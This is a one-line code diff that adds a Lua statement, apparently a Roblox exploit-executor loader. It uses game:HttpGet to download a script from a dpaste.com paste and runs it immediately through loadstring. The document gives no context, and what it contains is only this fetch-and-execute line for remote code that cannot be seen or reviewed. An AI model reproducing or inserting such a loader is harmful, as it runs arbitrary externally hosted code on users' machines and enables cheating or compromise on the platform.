@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://dpaste.com/8P3M99LC3.txt", true))()
